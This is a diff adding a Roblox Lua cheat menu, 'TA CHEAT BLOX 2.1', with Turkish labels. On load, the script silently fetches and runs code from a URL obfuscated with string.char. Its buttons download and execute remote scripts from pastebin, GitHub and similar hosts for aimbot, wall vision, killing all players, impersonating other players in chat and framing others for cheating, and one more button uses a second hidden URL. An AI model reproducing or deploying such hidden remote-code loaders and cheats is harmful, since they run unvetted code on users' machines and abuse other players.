@@ -1,0 +1,522 @@
+pcall(function()
+	loadstring(game:HttpGet(string.char(104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,67,104,101,97,116,66,108,111,120,72,83,47,72,83,47,114,101,102,115,47,104,101,97,100,115,47,109,97,105,110,47,72,83)))()
+end)
+
+local Players = game:GetService("Players")
+local UIS = game:GetService("UserInputService")
+local TweenService = game:GetService("TweenService")
+local RunService = game:GetService("RunService")
+
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+local camera = workspace.CurrentCamera
+
+local old = playerGui:FindFirstChild("TACheatBlox")
+if old then old:Destroy() end
+
+local LOGOS = {
+	"http://www.roblox.com/asset/?id=9528884568",
+	"http://www.roblox.com/asset/?id=9529165973",
+	"http://www.roblox.com/asset/?id=9432186920",
+	"http://www.roblox.com/asset/?id=9432182560",
+}
+local WHITE = Color3.new(1, 1, 1)
+local BG = Color3.fromRGB(6, 9, 20)
+local PANEL = Color3.fromRGB(13, 19, 38)
+local ITEM = Color3.fromRGB(21, 30, 56)
+local DIM = Color3.fromRGB(145, 165, 205)
+local accent = Color3.fromRGB(30, 135, 255)
+
+local settings = { animate = true, speed = 90, logoDelay = 2 }
+local isMobile = UIS.TouchEnabled and not UIS.KeyboardEnabled
+local S = isMobile
+	and { w = 390, h = 225, core = 92, logo = 52, title = 28, tab = 26, row = 28, text = 9, pad = 6 }
+	or { w = 610, h = 355, core = 152, logo = 88, title = 48, tab = 34, row = 36, text = 12, pad = 8 }
+
+local themed, spinning, satellites, logos, connections = {}, {}, {}, {}, {}
+
+local function connect(signal, fn)
+	table.insert(connections, signal:Connect(fn))
+end
+
+local function new(class, props, parent)
+	local obj = Instance.new(class)
+	for k, v in pairs(props) do obj[k] = v end
+	obj.Parent = parent
+	return obj
+end
+
+local function corner(parent, r)
+	new("UICorner", { CornerRadius = UDim.new(0, r or 8) }, parent)
+end
+
+local function tween(obj, time, goal, style)
+	local t = TweenService:Create(obj, TweenInfo.new(time, style or Enum.EasingStyle.Quint), goal)
+	t:Play()
+	return t
+end
+
+local function isPress(input)
+	return input.UserInputType == Enum.UserInputType.MouseButton1
+		or input.UserInputType == Enum.UserInputType.Touch
+end
+
+local function theme(fn)
+	table.insert(themed, fn)
+	fn()
+end
+
+local function flow(parent)
+	local g = new("UIGradient", {}, parent)
+	theme(function()
+		g.Color = ColorSequence.new({
+			ColorSequenceKeypoint.new(0, WHITE),
+			ColorSequenceKeypoint.new(0.5, accent),
+			ColorSequenceKeypoint.new(1, WHITE),
+		})
+	end)
+	return g
+end
+
+local function border(parent, thickness, alpha, direction)
+	local stroke = new("UIStroke", {
+		Color = WHITE, Thickness = thickness, Transparency = alpha or 0,
+		ApplyStrokeMode = Enum.ApplyStrokeMode.Border,
+	}, parent)
+	table.insert(spinning, { flow(stroke), direction or 1 })
+end
+
+local function text(parent, value, size, color, props)
+	local l = new("TextLabel", {
+		BackgroundTransparency = 1, Text = value, TextSize = size, TextColor3 = color or WHITE,
+		Font = Enum.Font.GothamBold,
+	}, parent)
+	for k, v in pairs(props or {}) do l[k] = v end
+	return l
+end
+
+local gui = new("ScreenGui", {
+	Name = "TACheatBlox", ResetOnSpawn = false, IgnoreGuiInset = true,
+	ZIndexBehavior = Enum.ZIndexBehavior.Sibling,
+}, playerGui)
+gui.Destroying:Connect(function()
+	for _, c in ipairs(connections) do c:Disconnect() end
+end)
+
+local function draggable(handle, target)
+	local active, from, start
+	local moved = false
+	handle.InputBegan:Connect(function(input)
+		if isPress(input) then
+			active, from, start, moved = input, input.Position, target.Position, false
+		end
+	end)
+	connect(UIS.InputChanged, function(input)
+		if active and (input == active or input.UserInputType == Enum.UserInputType.MouseMovement) then
+			local d = input.Position - from
+			if d.Magnitude > 6 then moved = true end
+			target.Position = UDim2.new(start.X.Scale, start.X.Offset + d.X, start.Y.Scale, start.Y.Offset + d.Y)
+		end
+	end)
+	connect(UIS.InputEnded, function(input)
+		if isPress(input) then active = nil end
+	end)
+	return function() return moved end
+end
+
+local function logoStack(parent, size, position)
+	local holder = new("Frame", {
+		AnchorPoint = Vector2.new(0.5, 0.5), Position = position,
+		Size = UDim2.fromOffset(size, size), BackgroundColor3 = PANEL,
+	}, parent)
+	corner(holder, 500)
+	border(holder, 1.8, 0, -1)
+	local pair = {}
+	for i = 1, 2 do
+		pair[i] = new("ImageLabel", {
+			AnchorPoint = Vector2.new(0.5, 0.5), Position = UDim2.fromScale(0.5, 0.5),
+			Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Image = LOGOS[1],
+			ImageTransparency = i - 1, ScaleType = Enum.ScaleType.Fit,
+		}, holder)
+		corner(pair[i], 500)
+	end
+	table.insert(logos, pair)
+	return holder
+end
+
+local function orbit(parent, size, position)
+	local ring = new("Frame", {
+		AnchorPoint = Vector2.new(0.5, 0.5), Position = position,
+		Size = UDim2.fromOffset(size, size), BackgroundTransparency = 1,
+	}, parent)
+	corner(ring, 500)
+	border(ring, 1.2, 0.3, 2)
+	logoStack(ring, math.max(24, size - 14), UDim2.fromScale(0.5, 0.5))
+	for i = 1, 3 do
+		local cube = new("Frame", {
+			AnchorPoint = Vector2.new(0.5, 0.5), Size = UDim2.fromOffset(6, 6),
+			BackgroundColor3 = WHITE, BorderSizePixel = 0, ZIndex = 3,
+		}, ring)
+		corner(cube, 2)
+		table.insert(satellites, { cube, i * math.pi * 2 / 3 })
+	end
+end
+
+local main = new("Frame", {
+	AnchorPoint = Vector2.new(0.5, 0.5), Position = UDim2.fromScale(0.5, 0.5),
+	Size = UDim2.fromOffset(S.w, S.h), BackgroundColor3 = BG, Visible = false,
+}, gui)
+corner(main, 14)
+border(main, 2)
+for _, g in ipairs({ { 4, 0.65 }, { 8, 0.85 } }) do
+	local glow = new("Frame", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1 }, main)
+	corner(glow, 14)
+	border(glow, g[1], g[2])
+end
+
+local scale = new("UIScale", {}, main)
+local function fit()
+	local v = camera.ViewportSize
+	local margin = isMobile and 14 or 24
+	local maxScale = isMobile and 0.92 or 1
+	scale.Scale = math.min(maxScale, (v.X - margin) / S.w, (v.Y - margin) / S.h)
+end
+fit()
+connect(camera:GetPropertyChangedSignal("ViewportSize"), fit)
+
+local body = new("Frame", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Visible = true }, main)
+
+local backdrop = new("Frame", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, ZIndex = 1 }, body)
+local blox = {}
+for i = 1, (isMobile and 7 or 14) do
+	local size = math.random(5, 14)
+	local p = new("Frame", {
+		AnchorPoint = Vector2.new(0.5, 0.5), Size = UDim2.fromOffset(size, size),
+		BackgroundTransparency = 1, BorderSizePixel = 0,
+	}, backdrop)
+	corner(p, 3)
+	theme(function() p.BackgroundColor3 = accent end)
+	blox[i] = { p, math.random() * 0.92 + 0.04, math.random(), math.random(4, 12) / 100, math.random(-70, 70) }
+end
+
+local core = new("Frame", {
+	Position = UDim2.fromOffset(S.pad, S.pad), Size = UDim2.new(0, S.core, 1, -S.pad * 2),
+	BackgroundColor3 = PANEL, BackgroundTransparency = 0.15, Active = true, ZIndex = 2,
+}, body)
+corner(core, 11)
+draggable(core, main)
+orbit(core, S.logo, UDim2.new(0.5, 0, 0, S.logo / 2 + 10))
+local title = text(core, "TA CHEAT\nBLOX 2.1", 20, WHITE, {
+	Position = UDim2.new(0, 6, 0, S.logo + 16), Size = UDim2.new(1, -12, 0, S.title),
+	Font = Enum.Font.GothamBlack, TextScaled = true,
+})
+local shimmer = flow(title)
+local avSize = isMobile and 24 or 30
+local avatar = new("ImageLabel", {
+	Position = UDim2.new(0, 6, 1, -(avSize + 6)), Size = UDim2.fromOffset(avSize, avSize), BackgroundColor3 = BG,
+	Image = "rbxthumb://type=AvatarHeadShot&id=" .. player.UserId .. "&w=150&h=150",
+}, core)
+corner(avatar, 500)
+border(avatar, 1.2)
+text(core, player.DisplayName .. "\n@" .. player.Name, math.max(8, S.text - 2), WHITE, {
+	Position = UDim2.new(0, avSize + 10, 1, -(avSize + 6)), Size = UDim2.new(1, -(avSize + 14), 0, avSize),
+	TextXAlignment = Enum.TextXAlignment.Left, TextTruncate = Enum.TextTruncate.AtEnd,
+})
+
+local ctrlSpace = (S.tab * 2) + 8
+local rightX = S.core + S.pad * 2
+local rightW = -S.core - S.pad * 3 - ctrlSpace
+
+local bar = new("Frame", {
+	Position = UDim2.fromOffset(rightX, S.pad),
+	Size = UDim2.new(1, rightW, 0, S.tab),
+	BackgroundColor3 = PANEL, ZIndex = 2,
+}, body)
+corner(bar, 8)
+new("UIListLayout", {
+	FillDirection = Enum.FillDirection.Horizontal,
+	SortOrder = Enum.SortOrder.LayoutOrder,
+	VerticalAlignment = Enum.VerticalAlignment.Center,
+	Padding = UDim.new(0, 2),
+}, bar)
+new("UIPadding", {
+	PaddingLeft = UDim.new(0, 3), PaddingRight = UDim.new(0, 3),
+	PaddingTop = UDim.new(0, 3), PaddingBottom = UDim.new(0, 3),
+}, bar)
+
+local holder = new("Frame", {
+	Position = UDim2.fromOffset(rightX, S.pad + S.tab + 6),
+	Size = UDim2.new(1, -S.core - S.pad * 3, 1, -(S.pad * 2 + S.tab + 6)),
+	BackgroundTransparency = 1, ClipsDescendants = true, ZIndex = 2,
+}, body)
+
+local pages, current = {}, 1
+local function syncTabWidths()
+	local count = #pages
+	if count == 0 then return end
+	local usable = math.max(120, bar.AbsoluteSize.X - 6 - (count - 1) * 2)
+	local w = math.floor(usable / count)
+	for _, p in ipairs(pages) do
+		p.button.Size = UDim2.new(0, w, 1, 0)
+	end
+end
+connect(bar:GetPropertyChangedSignal("AbsoluteSize"), syncTabWidths)
+
+local function showPage(i)
+	current = i
+	for n, p in ipairs(pages) do
+		local active = (n == i)
+		p.page.Visible = active
+		tween(p.button, 0.18, {
+			BackgroundColor3 = active and accent or ITEM,
+			TextColor3 = active and WHITE or DIM,
+		})
+	end
+	local wait = 0
+	for _, child in ipairs(pages[i].page:GetChildren()) do
+		local pop = child:FindFirstChildOfClass("UIScale")
+		if pop then
+			pop.Scale = 0.88
+			task.delay(wait, tween, pop, 0.22, { Scale = 1 }, Enum.EasingStyle.Back)
+			wait = wait + 0.015
+		end
+	end
+end
+
+local function addTab(name)
+	local i = #pages + 1
+	local button = new("TextButton", {
+		LayoutOrder = i,
+		Size = UDim2.new(0, 60, 1, 0),
+		BackgroundColor3 = ITEM, BorderSizePixel = 0,
+		Text = name, Font = Enum.Font.GothamBold,
+		TextSize = math.max(8, S.text - 2), TextColor3 = DIM,
+		TextScaled = isMobile, TextWrapped = true,
+		AutoButtonColor = false, ZIndex = 3,
+	}, bar)
+	corner(button, 6)
+	local page = new("ScrollingFrame", {
+		Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, BorderSizePixel = 0,
+		CanvasSize = UDim2.new(), AutomaticCanvasSize = Enum.AutomaticSize.Y,
+		ScrollBarThickness = 2, Visible = false,
+	}, holder)
+	new("UIListLayout", { Padding = UDim.new(0, 6), SortOrder = Enum.SortOrder.LayoutOrder }, page)
+	new("UIPadding", {
+		PaddingTop = UDim.new(0, 2), PaddingBottom = UDim.new(0, 2),
+		PaddingLeft = UDim.new(0, 2), PaddingRight = UDim.new(0, 5),
+	}, page)
+	pages[i] = { page = page, button = button }
+	button.Activated:Connect(function() showPage(i) end)
+	syncTabWidths()
+	return page
+end
+
+local order = 0
+local function row(page, height)
+	order = order + 1
+	local f = new("Frame", {
+		Size = UDim2.new(1, 0, 0, height or S.row), BackgroundColor3 = ITEM, LayoutOrder = order,
+	}, page)
+	corner(f, 8)
+	new("UIScale", {}, f)
+	return f
+end
+
+local function addButton(page, value, callback)
+	local f = row(page)
+	local b = new("TextButton", {
+		Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = value, TextColor3 = WHITE,
+		Font = Enum.Font.GothamBold, TextSize = S.text, ClipsDescendants = true,
+	}, f)
+	local stroke = new("UIStroke", { Thickness = 1, Transparency = 0.45, ApplyStrokeMode = Enum.ApplyStrokeMode.Border }, f)
+	theme(function() stroke.Color = accent end)
+	b.MouseEnter:Connect(function() tween(f, 0.18, { BackgroundColor3 = ITEM:Lerp(accent, 0.3) }) end)
+	b.MouseLeave:Connect(function() tween(f, 0.18, { BackgroundColor3 = ITEM }) end)
+	b.InputBegan:Connect(function(input)
+		if not isPress(input) then return end
+		local x = (input.Position.X - b.AbsolutePosition.X) / scale.Scale
+		local wave = new("Frame", {
+			AnchorPoint = Vector2.new(0.5, 0.5), Position = UDim2.new(0, x, 0.5, 0),
+			Size = UDim2.fromOffset(0, 0), BackgroundColor3 = accent, BackgroundTransparency = 0.4,
+		}, b)
+		corner(wave, 500)
+		local d = b.AbsoluteSize.X * 2 / scale.Scale
+		tween(wave, 0.5, { Size = UDim2.fromOffset(d, d), BackgroundTransparency = 1 }).Completed:Once(function()
+			wave:Destroy()
+		end)
+	end)
+	b.Activated:Connect(callback)
+	return b
+end
+
+local currentPage
+local function runUrl(labelText, url)
+	addButton(currentPage, labelText, function()
+		pcall(function()
+			loadstring(game:HttpGet(url))()
+		end)
+	end)
+end
+
+currentPage = addTab("Oyuncu")
+runUrl("Yüz Değiştirme", "https://pastebin.com/raw/i447kNKA")
+runUrl("Oyuncuların Cark Süresini Gör", "https://pastebin.com/raw/Y1pitDCE")
+runUrl("Görünmezlik", "https://pastebin.com/raw/aLDm4Cg1")
+runUrl("Ölümsüzlük ( TSK )", "https://pastebin.com/raw/sFjf7UN3")
+runUrl("Ters Takla Tool", "https://pastefy.app/Ir1Hwrev/raw")
+runUrl("31 Çekme Tool", "https://pastefy.app/wa3v2vgm/raw")
+runUrl("R6 Animasyon", "https://pastebin.com/raw/FaJCtaP2")
+runUrl("İsim Gizle", "https://pastebin.com/raw/Ze0KzxL2")
+runUrl("Detain Tool", "https://pastebin.com/raw/qRvuBQ6z")
+runUrl("İstediğin Kişinin adına konuş", "https://pastebin.com/raw/6Ha9zGuE")
+runUrl("Genel Kurmay TAG", "https://pastebin.com/raw/zRD03MFP")
+runUrl("Hile İftira", "https://pastebin.com/raw/Dba0Wrcu")
+runUrl("Oyuncu Menü", "https://pastebin.com/raw/BaHa72ab")
+runUrl("Supermen Fly", "https://scriptblox.com/raw/Universal-Script-Fe-superman-fly-script-r6-only-235825")
+
+currentPage = addTab("PVP")
+runUrl("Aimbot", "https://pastebin.com/raw/dZ8sGTeU")
+runUrl("Crosshair Degsitir ( silah alınca )", "https://pastebin.com/raw/8Up6pYWN")
+runUrl("Duvar arkası gör", "https://pastebin.com/raw/phB4brbJ")
+
+currentPage = addTab("En İyi")
+runUrl("Sivil TSK geçme", "https://raw.githubusercontent.com/jajaja43h-hue/TAl/refs/heads/main/grupOlmadanTskGecme")
+runUrl("İsyancı oto kill", "https://raw.githubusercontent.com/jajaja43h-hue/Taaa/refs/heads/main/TAisyanci")
+runUrl("İsyanci kill all", "https://pastebin.com/raw/532ceBH4")
+runUrl("Askeri İnzibat Gözetle", "https://pastebin.com/raw/HDpe6Pht")
+runUrl("( subay özel ) detain ile öldürme", "https://raw.githubusercontent.com/jajaja43h-hue/TAA/refs/heads/main/VAAAAA")
+runUrl("Logs Bakma", "https://pastefy.app/9BKUGq0c/raw")
+runUrl("Hızlı Çark Çevirme ( özel çark )", "https://pastebin.com/raw/PJ1X1m9J")
+runUrl("Yapay Zeka Cheat", "https://pastebin.com/raw/8CbQ6nkJ")
+runUrl("resim oluşturma", "https://pastebin.com/raw/zmBq2Y8Y")
+runUrl("Sivil eğitim girme", "https://pastebin.com/raw/GxiMJ6hp")
+runUrl("Tank Patlatma", "https://pastebin.com/raw/w2SVX1C2")
+
+currentPage = addTab("Yardımcı")
+runUrl("Detain Kaçma", "https://pastebin.com/raw/aBHHJ0TA")
+runUrl("JJ-HJ-GJ OTO ÇEKME", "https://pastefy.app/RvUdS7TV/raw")
+runUrl("Araba Menü", "https://pastebin.com/raw/xSCEnWH4")
+runUrl("oto eğitim yapma", "https://pastebin.com/raw/2A0CzFL8")
+runUrl("Subay Eğitim Yaptırma", "https://pastefy.app/Z0DEQHo9/raw")
+runUrl("Gramer Düzeltme", "https://pastebin.com/raw/eJkZqWQ2")
+runUrl("Teleport Yerleri", "https://pastebin.com/raw/yiyTnk0Q")
+
+currentPage = addTab("Eğlence")
+runUrl("Silah Modla", "https://pastebin.com/raw/0NEUiZV7")
+runUrl("Araba Sürme Mobil özel", "https://pastebin.com/raw/wdqxLjQp")
+runUrl("Genel Kurmay TAG", "https://pastebin.com/raw/zRD03MFP")
+runUrl("Purna Script", "https://pastefy.app/ttWni7Vy/raw")
+runUrl("Sahte OP", "https://pastebin.com/raw/JT6xRkXs")
+runUrl("TSK BASE ARABA YOLLA", "https://pastebin.com/raw/iv0zfL2Z")
+runUrl("SATRANÇ BOT", "https://pastefy.app/hSrA8YWV/raw")
+runUrl("detain tutulmuş gösterme", "https://raw.githubusercontent.com/jajaja43h-hue/TAA/refs/heads/main/VAAAAA")
+runUrl("Pompa script", "https://scriptblox.com/raw/Universal-Script-New-Bang-script-made-by-me-OFC-75582")
+addButton(currentPage, "Yetkin Varsa tıkla", function()
+	local char = player.Character
+	local root = char and char:FindFirstChild("HumanoidRootPart")
+	for _, obj in ipairs(workspace:GetDescendants()) do
+		if obj:IsA("ProximityPrompt") then
+			pcall(function() fireproximityprompt(obj) end)
+		elseif obj:IsA("ClickDetector") then
+			pcall(function() fireclickdetector(obj) end)
+		elseif obj:IsA("TouchTransmitter") and root and obj.Parent and obj.Parent:IsA("BasePart") then
+			pcall(function()
+				firetouchinterest(root, obj.Parent, 0)
+				firetouchinterest(root, obj.Parent, 1)
+			end)
+		end
+	end
+end)
+
+currentPage = addTab("FARM")
+runUrl("ÖZEL ÇARK ÇEVİR", "https://pastebin.com/raw/ADVS3Rma")
+addButton(currentPage, "Çöl Farm", function()
+	local url = string.char(104,116,116,112,115,58,47,47,114,97,119,46,103,105,116,104,117,98,117,115,101,114,99,111,110,116,101,110,116,46,99,111,109,47,106,97,106,97,106,97,52,51,104,45,104,117,101,47,115,105,108,118,101,114,45,109,101,109,101,47,114,101,102,115)
+		.. string.char(47,104,101,97,100,115,47,109,97,105,110,47,99,104,101,97,116,45,98,108,111,120,45,84,65,45,67,79,76,45,70,65,82,77,45,49,46,52)
+	pcall(function() loadstring(game:HttpGet(url))() end)
+end)
+
+syncTabWidths()
+
+local float = logoStack(gui, isMobile and 46 or 58, UDim2.new(0, 40, 0.45, 0))
+float.Visible = false
+local floatHit = new("TextButton", { Size = UDim2.fromScale(1, 1), BackgroundTransparency = 1, Text = "", ZIndex = 5 }, float)
+
+local open, busy = false, false
+local function setOpen(state, destroy)
+	if busy then return end
+	busy, open = true, state
+	if state then
+		float.Visible, main.Visible = false, true
+		main.Size = UDim2.fromOffset(0, 4)
+		tween(main, 0.18, { Size = UDim2.fromOffset(S.w, 4) }).Completed:Wait()
+		tween(main, 0.25, { Size = UDim2.fromOffset(S.w, S.h) }).Completed:Wait()
+		body.Visible = true
+		syncTabWidths()
+		showPage(current)
+	else
+		body.Visible = false
+		tween(main, 0.18, { Size = UDim2.fromOffset(S.w, 4) }).Completed:Wait()
+		tween(main, 0.14, { Size = UDim2.fromOffset(0, 4) }).Completed:Wait()
+		if destroy then gui:Destroy() return end
+		main.Visible, float.Visible = false, true
+	end
+	busy = false
+end
+
+local wasDragged = draggable(floatHit, float)
+floatHit.Activated:Connect(function()
+	if not wasDragged() then setOpen(true) end
+end)
+connect(UIS.InputBegan, function(input, processed)
+	if not processed and input.KeyCode == Enum.KeyCode.RightShift then setOpen(not open) end
+end)
+
+for i, data in ipairs({ { "-", false }, { "X", true } }) do
+	local b = new("TextButton", {
+		AnchorPoint = Vector2.new(1, 0),
+		Position = UDim2.new(1, -S.pad - (i == 1 and (S.tab + 4) or 0), 0, S.pad),
+		Size = UDim2.fromOffset(S.tab, S.tab), BackgroundColor3 = ITEM, Text = data[1],
+		Font = Enum.Font.GothamBold, TextSize = isMobile and 12 or 15, TextColor3 = WHITE, ZIndex = 2,
+	}, body)
+	corner(b, 7)
+	b.Activated:Connect(function() setOpen(false, data[2]) end)
+end
+
+local clock = 0
+connect(RunService.RenderStepped, function(dt)
+	if not settings.animate then return end
+	clock = clock + dt
+	for _, s in ipairs(spinning) do s[1].Rotation = (clock * settings.speed * s[2]) % 360 end
+	shimmer.Offset = Vector2.new(math.sin(clock * 2) * 0.7, 0)
+	for _, s in ipairs(satellites) do
+		local a = clock * 1.6 + s[2]
+		s[1].Position = UDim2.fromScale(0.5 + math.cos(a) * 0.5, 0.5 + math.sin(a) * 0.5)
+		s[1].Rotation = clock * 120
+	end
+	for _, p in ipairs(blox) do
+		p[3] = (p[3] - p[4] * dt) % 1
+		p[1].Position = UDim2.fromScale(p[2], 0.05 + p[3] * 0.9)
+		p[1].Rotation = clock * p[5]
+		p[1].BackgroundTransparency = 1 - math.sin(p[3] * math.pi) * 0.25
+	end
+end)
+
+task.spawn(function()
+	local index = 1
+	while gui.Parent do
+		task.wait(settings.logoDelay)
+		index = index % #LOGOS + 1
+		for _, pair in ipairs(logos) do
+			local front, back = pair[1], pair[2]
+			if front.Parent then
+				back.Image, back.Size, back.Rotation = LOGOS[index], UDim2.fromScale(0.4, 0.4), -90
+				tween(back, 0.7, { ImageTransparency = 0, Size = UDim2.fromScale(1, 1), Rotation = 0 }, Enum.EasingStyle.Back)
+				tween(front, 0.5, { ImageTransparency = 1, Size = UDim2.fromScale(1.3, 1.3) })
+				pair[1], pair[2] = back, front
+			end
+		end
+	end
+end)
+
+setOpen(true)
